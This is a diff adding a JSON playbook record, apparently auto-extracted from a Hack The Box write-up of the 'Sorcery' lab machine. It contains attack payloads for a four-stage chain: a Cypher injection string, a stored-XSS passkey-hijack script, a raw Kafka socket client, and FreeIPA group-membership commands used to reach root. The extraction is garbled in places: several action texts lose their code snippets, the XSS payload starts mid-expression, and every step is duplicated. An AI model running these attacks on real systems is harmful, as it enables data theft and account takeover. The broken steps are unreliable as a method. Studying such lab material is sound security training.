@@ -1,0 +1,306 @@
+{
+  "id": "momenbasel-htb-writeups-sorcery-90dc258",
+  "technique_id": "TECH-F951AFE777FAD49B",
+  "name": "Sorcery",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Hack The Box",
+  "difficulty": "insane",
+  "os": "Linux",
+  "services": [
+    "http",
+    "https"
+  ],
+  "technologies": [
+    "Node.js",
+    "Python",
+    "Apache"
+  ],
+  "description": "Sorcery is a four-stage Insane chain across modern application layers: 1. Cypher Injection in a Neo4j-backed graph application 2. XSS in Passkey (WebAuthn) Registration to attach an attacker-controlled authenticator to a privileged account 3. Kafka Wire Protocol exploitation for inter-service pivot 4. FreeIPA misconfiguration / privilege escalation for root Each layer is independently rare; chained together they make Sorcery one of the most realistic enterprise-targeting Insane boxes HTB has shipped.",
+  "concept": "Sorcery is a four-stage Insane chain across modern application layers: 1. Cypher Injection in a Neo4j-backed graph application 2. XSS in Passkey (WebAuthn) Registration to attach an attacker-controlled authenticator to a privileged account 3. Kafka Wire Protocol exploitation for inter-service pivot 4. FreeIPA misconfiguration / privilege escalation for root Each layer is independently rare; chained together they make Sorcery one of the most realistic enterprise-targeting Insane boxes HTB has shipped.",
+  "objective": "Reproduce the documented solution for Sorcery and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Cypher injection in Neo4j (MATCH (u {name: '$input'}) -> escape with '})RETURN u UNION MATCH ...)",
+    "Neo4j LOAD CSV FROM for arbitrary HTTP fetch / SSRF",
+    "WebAuthn registration XSS - inject script into the credential-name field, executed in admin context when the admin reviews registered passkeys",
+    "Stealing the WebAuthn registration ceremony to register an attacker authenticator on the admin account",
+    "Kafka wire protocol crafting (ApiVersions, Produce, Fetch) to bypass HTTP gateways",
+    "Kafka consumer abuse to read internal service messages",
+    "FreeIPA privilege escalation - HBAC misconfig, sudo rules referencing IPA groups, ipa-getkeytab extraction"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [
+    "Cypher injection is the Neo4j sibling of SQLi - identical mental model, almost no defensive tooling.",
+    "WebAuthn / passkeys add a new XSS sink: the credential name field. The phishable step is registration, not authentication.",
+    "Kafka over a \"thin\" gateway is one of the highest-impact lateral primitives in cloud-native stacks - raw wire-protocol fluency is becoming required for red teams.",
+    "FreeIPA is the Linux AD - same exploitable design patterns (HBAC rules, sudo references to group names, service keytab extraction).",
+    "An Insane box combines obscure layers; the technique inventory is the bottleneck, not exploitation skill."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "momenbasel/htb-writeups",
+    "url": "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/insane/Sorcery/README.md",
+    "author": "momenbasel",
+    "license": "MIT",
+    "path": "machines/insane/Sorcery/README.md",
+    "commit": "a3a1efa73e3a935bc423941ac622fde48475b6c6",
+    "retrieved_at": "2026-11-23T21:43:43.480460+00:00",
+    "content_sha256": "05ef49af19119b6d535f24b64ac45e455a881e393beae3b7293a815e3db2b916",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "external_writeups": [
+      "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/insane/Sorcery/README.md"
+    ],
+    "playbook_sha256": "b58d1df0c9b0f88835d1a0e867fd7f6cda6da2528fef9b435520b14a1c1a543b",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/insane/Sorcery/README.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/insane/Sorcery/README.md"
+  ],
+  "source_repository": "momenbasel/htb-writeups",
+  "author": "momenbasel",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-23T21:43:43.480522+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Sorcery",
+      "general",
+      "Hack The Box"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": "Linux"
+  },
+  "steps": [
+    {
+      "id": "1-cypher-injection",
+      "phase": "exploitation",
+      "title": "1. Cypher Injection",
+      "action": "App lookup endpoint: Translates server-side to: Inject with closing quote + UNION: Dump the secrets node, revealing registration tokens and user enumeration.\n\nDocumented artifact:\nGET /api/wizard?name=Merlin",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "revealing registration tokens and user enumeration.",
+      "next_step": "2. WebAuthn Passkey Registration XSS",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "1-cypher-injection-command-2",
+      "phase": "exploitation",
+      "title": "1. Cypher Injection (command 2)",
+      "action": "App lookup endpoint: Translates server-side to: Inject with closing quote + UNION: Dump the secrets node, revealing registration tokens and user enumeration.\n\nDocumented artifact:\nMATCH (w:Wizard {name: 'Merlin'}) RETURN w",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "cypher",
+      "tool": "",
+      "expected": "revealing registration tokens and user enumeration.",
+      "next_step": "2. WebAuthn Passkey Registration XSS",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "1-cypher-injection-command-3",
+      "phase": "exploitation",
+      "title": "1. Cypher Injection (command 3)",
+      "action": "App lookup endpoint: Translates server-side to: Inject with closing quote + UNION: Dump the secrets node, revealing registration tokens and user enumeration.\n\nDocumented artifact:\n?name=Merlin'}) RETURN w UNION MATCH (n) WHERE n:Secret RETURN n //",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "revealing registration tokens and user enumeration.",
+      "next_step": "2. WebAuthn Passkey Registration XSS",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-webauthn-passkey-registration-xss",
+      "phase": "analysis",
+      "title": "2. WebAuthn Passkey Registration XSS",
+      "action": "Admin reviews registered passkeys at /admin/passkeys. The credential.name field is rendered without sanitisation. Register a credential with name: When the admin loads the page, their browser registers an attacker-controlled authenticator on the admin account. Log in as admin with the attacker passkey.\n\nDocumented artifact:\nr.json()).then(c=>{\n  // c contains the challenge - forge an attacker authenticator response\n  navigator.credentials.create({publicKey:{...c, user:{id:Uint8Array.from('admin'.split('').map(c=>c.charCodeAt(0))), name:'admin', displayName:'admin'}}})\n  .then(cred=>fetch('/api/admin/webauthn/register/complete',{method:'POST',body:JSON.stringify(cred)}))\n})\">",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "html",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. Kafka Wire Protocol Pivot",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-kafka-wire-protocol-pivot",
+      "phase": "lateral_movement",
+      "title": "3. Kafka Wire Protocol Pivot",
+      "action": "Admin dashboard exposes a Kafka management UI. Direct Kafka broker (port 9092) is firewalled - but a thin HTTP proxy forwards bytes if the first byte matches the Kafka ApiVersions request opcode. Craft raw bytes: Enumerate topics, fetch messages from internal-creds topic, recover service-account credentials.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import socket, struct\ndef kafka_req(api_key, api_version, correlation_id, client_id, payload=b''):\n    body = struct.pack('>hhi', api_key, api_version, correlation_id)\n    body += struct.pack('>h', len(client_id)) + client_id.encode()\n    body += payload\n    return struct.pack('>i', len(body)) + body\n\n# ApiVersions (api_key=18)\ns = socket.create_connection(('sorcery.htb', 8081))\ns.send(kafka_req(18, 0, 1, 'pwn'))\nprint(s.recv(4096))",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "4. FreeIPA Privesc",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-freeipa-privesc",
+      "phase": "privilege_escalation",
+      "title": "4. FreeIPA Privesc",
+      "action": "Recovered service creds let you kinit into IPA:",
+      "purpose": "",
+      "precondition": "",
+      "command": "kinit svc-app@SORCERY.HTB\nipa user-find\nipa hbacrule-show\nsudo -l   # rule references 'sysadmin' IPA group\n# Add yourself if WriteMember on the group:\nipa group-add-member sysadmin --users=svc-app\n# Re-kinit and exploit sudo rule for root",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "1-cypher-injection",
+      "phase": "exploitation",
+      "title": "1. Cypher Injection",
+      "action": "App lookup endpoint: Translates server-side to: Inject with closing quote + UNION: Dump the secrets node, revealing registration tokens and user enumeration.\n\nDocumented artifact:\nGET /api/wizard?name=Merlin",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "revealing registration tokens and user enumeration.",
+      "next_step": "2. WebAuthn Passkey Registration XSS",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "1-cypher-injection-command-2",
+      "phase": "exploitation",
+      "title": "1. Cypher Injection (command 2)",
+      "action": "App lookup endpoint: Translates server-side to: Inject with closing quote + UNION: Dump the secrets node, revealing registration tokens and user enumeration.\n\nDocumented artifact:\nMATCH (w:Wizard {name: 'Merlin'}) RETURN w",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "cypher",
+      "tool": "",
+      "expected": "revealing registration tokens and user enumeration.",
+      "next_step": "2. WebAuthn Passkey Registration XSS",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "1-cypher-injection-command-3",
+      "phase": "exploitation",
+      "title": "1. Cypher Injection (command 3)",
+      "action": "App lookup endpoint: Translates server-side to: Inject with closing quote + UNION: Dump the secrets node, revealing registration tokens and user enumeration.\n\nDocumented artifact:\n?name=Merlin'}) RETURN w UNION MATCH (n) WHERE n:Secret RETURN n //",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "revealing registration tokens and user enumeration.",
+      "next_step": "2. WebAuthn Passkey Registration XSS",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-webauthn-passkey-registration-xss",
+      "phase": "analysis",
+      "title": "2. WebAuthn Passkey Registration XSS",
+      "action": "Admin reviews registered passkeys at /admin/passkeys. The credential.name field is rendered without sanitisation. Register a credential with name: When the admin loads the page, their browser registers an attacker-controlled authenticator on the admin account. Log in as admin with the attacker passkey.\n\nDocumented artifact:\nr.json()).then(c=>{\n  // c contains the challenge - forge an attacker authenticator response\n  navigator.credentials.create({publicKey:{...c, user:{id:Uint8Array.from('admin'.split('').map(c=>c.charCodeAt(0))), name:'admin', displayName:'admin'}}})\n  .then(cred=>fetch('/api/admin/webauthn/register/complete',{method:'POST',body:JSON.stringify(cred)}))\n})\">",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "html",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. Kafka Wire Protocol Pivot",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-kafka-wire-protocol-pivot",
+      "phase": "lateral_movement",
+      "title": "3. Kafka Wire Protocol Pivot",
+      "action": "Admin dashboard exposes a Kafka management UI. Direct Kafka broker (port 9092) is firewalled - but a thin HTTP proxy forwards bytes if the first byte matches the Kafka ApiVersions request opcode. Craft raw bytes: Enumerate topics, fetch messages from internal-creds topic, recover service-account credentials.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import socket, struct\ndef kafka_req(api_key, api_version, correlation_id, client_id, payload=b''):\n    body = struct.pack('>hhi', api_key, api_version, correlation_id)\n    body += struct.pack('>h', len(client_id)) + client_id.encode()\n    body += payload\n    return struct.pack('>i', len(body)) + body\n\n# ApiVersions (api_key=18)\ns = socket.create_connection(('sorcery.htb', 8081))\ns.send(kafka_req(18, 0, 1, 'pwn'))\nprint(s.recv(4096))",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "4. FreeIPA Privesc",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-freeipa-privesc",
+      "phase": "privilege_escalation",
+      "title": "4. FreeIPA Privesc",
+      "action": "Recovered service creds let you kinit into IPA:",
+      "purpose": "",
+      "precondition": "",
+      "command": "kinit svc-app@SORCERY.HTB\nipa user-find\nipa hbacrule-show\nsudo -l   # rule references 'sysadmin' IPA group\n# Add yourself if WriteMember on the group:\nipa group-add-member sysadmin --users=svc-app\n# Re-kinit and exploit sudo rule for root",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-23T21:43:43.483211+00:00",
+  "updated_at": "2026-11-26T16:35:35.422929+00:00"
+}
